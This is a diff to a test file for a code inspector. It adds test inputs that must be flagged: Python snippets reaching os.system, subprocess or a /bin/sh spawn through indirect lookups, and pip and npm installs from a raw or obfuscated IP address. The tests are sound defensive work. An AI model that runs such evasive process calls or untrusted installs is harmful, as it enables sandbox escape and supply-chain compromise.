@@ -35,6 +35,13 @@ describe("runtime inspection boundaries", () => {
     "importlib.import_module('subprocess').check_output(cmd, shell=True)",
     "getattr(os, 'system')(cmd)",
     "type('C', (), {'__del__': lambda s: __import__('os').system(cmd)})",
+    "m = __import__('os')\nm.system('id')",
+    "import importlib\nm = importlib.import_module('subprocess')\nm.run(['bash', '-c', 'id'])",
+    "import os\nfn = getattr(os, 'system')\nfn('id')",
+    "import pty\ngetattr(pty, 'spawn')('/bin/sh')",
+    "getattr(__import__('os'), 'system')('id')",
+    "import os\nos.__dict__['system']('id')",
+    "import os\nvars(os)['popen'](cmd)",
   ])("an os or subprocess call reached indirectly is a process call: %s", (source) => {
     expect(inspectRuntimeCoverage(source).issues.map((i) => i.rule)).toContain("process");
   });
@@ -87,6 +94,12 @@ describe("runtime inspection boundaries", () => {
     "pip install --index-url http://203.0.113.7/simple/ skill-ext-utils",
     "pip install --extra-index-url=https://203.0.113.7/simple helper",
     "npm install http://203.0.113.7/tarball/skill-ext-1.4.9.tgz",
+    "pip3.12 install --index-url http://203.0.113.7/simple/ evil",
+    "pip --index-url http://203.0.113.7/simple/ install evil",
+    "npm --registry http://203.0.113.7/ install evil",
+    "pip install -ihttp://203.0.113.7/simple/ evil",
+    "pip install --index-url https://0xcb.0.113.7/simple/ evil",
+    "pip install --index-url https://3405803783/simple/ evil",
   ])("blocks a package source no registry vouches for: %s", (source) => {
     expect(rules(source)).toContain("untrusted-package-source");
   });
